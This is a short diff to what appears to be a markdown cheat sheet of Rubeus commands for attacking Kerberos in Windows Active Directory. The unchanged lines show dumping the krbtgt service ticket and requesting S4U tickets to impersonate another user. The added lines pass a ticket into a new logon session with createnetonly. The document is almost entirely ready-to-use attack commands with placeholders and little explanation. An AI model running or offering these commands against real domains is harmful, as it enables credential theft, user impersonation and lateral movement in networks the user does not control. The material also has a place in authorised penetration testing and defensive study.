@@ -50,5 +50,11 @@ Rubeus.exe dump /luid:<luid> /service:krbtgt /nowrap
 Rubeus.exe s4u /user:<machine account> /impersonateuser:<user to impersonate> /msdsspn:<SPN> /ticket:<TGT>
 ```
 
+# Then pass the ticket into a logon session
+
+```
+Rubeus.exe createnetonly /program:<program> /domain:<domain> /username:<username> /password:<fakepassword> /ticket:<ticket>
+```
+
 
 
